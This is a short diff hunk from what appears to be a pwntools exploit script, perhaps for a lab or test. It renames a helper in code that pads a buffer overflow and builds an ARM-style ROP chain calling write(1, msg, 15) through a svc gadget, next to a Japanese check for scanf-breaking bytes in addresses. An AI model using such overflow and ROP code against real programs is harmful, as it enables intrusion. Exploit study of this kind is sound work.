@@ -38,7 +38,7 @@ def run() -> bool:
             log.failure(f"{name} のアドレス {addr:#x} が空白を含む（scanf で切れる）")
             return False
 
-    chain = flat(
+    chain = flat_arch(
         b"A" * OFF_PC,
         p32(pop), p32(1), p32(msg), p32(len(MARKER)), p32(4),   # write(1, msg, 15)
         p32(svc),
